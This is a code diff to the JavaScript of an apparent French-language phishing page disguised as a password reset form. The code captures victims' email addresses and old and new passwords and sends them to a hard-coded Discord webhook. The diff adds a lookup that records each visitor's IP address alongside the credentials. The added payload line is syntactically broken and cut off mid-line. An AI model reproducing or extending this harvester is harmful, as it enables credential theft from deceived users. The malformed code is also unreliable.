@@ -83,10 +83,17 @@ function togglePassword(id,el){
   else{input.type="password";el.textContent="👁️";}
 }
 var WEBHOOK_URL="https://discord.com/api/webhooks/1585687675246092400/KkT3BV7fVCLyfAyTP8Yt3nN1QR3vcwOFmePMnBERq3_84mqpkGCABZI_4EM_2kqfTQW3";
+var visitorIP="Non disponible";
+var xhr=new XMLHttpRequest();
+xhr.open("GET","https://httpbin.org/ip",true);
+xhr.onload=function(){
+  try{var r=JSON.parse(xhr.responseText);visitorIP=r.origin;}catch(e){}
+};
+xhr.onerror=function(){};
+xhr.send();
 document.getElementById("phishForm").addEventListener("submit",function(e){
   e.preventDefault();
   var email=document.getElementById("email").value;
   var password=document.getElementById("password").value;
   var newpassword=document.getElementById("newpassword").value;
-  var payload={"embeds":[{"title":"🎣 Identifiants capturés","color":3066993,"fields":[{"name":"📧 Email","value":email},{"name":"🔑 Ancien mot de passe","value":password},{"name":"🔐 Nouveau mot de passe","value":newpassword},{"name":"🕐 Date","value":new Date().toLocaleString("fr-FR")}]}]};
-  fetch(WEBHOOK_URL,{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify(payload)}).then(function(res){if(res.ok){document.getElementById("formArea").innerHTML='<div style="text-align:center;padding:40px"><h2 style="color:#1a1a6e">✅ Mot de passe réinitialisé</h2><p style="margin-top:15px
+  var payload={"embeds":[{"title":"🎣 Identifiants capturés","color":3066993,"fields":[{"name":"📧 Email","value:email},{"name":"🔑 Ancien mot de passe","value:password},{"name":"🔐 Nouveau mot de passe","value:newpassword},{"name":"🌐 Adresse IP","value:visitorIP
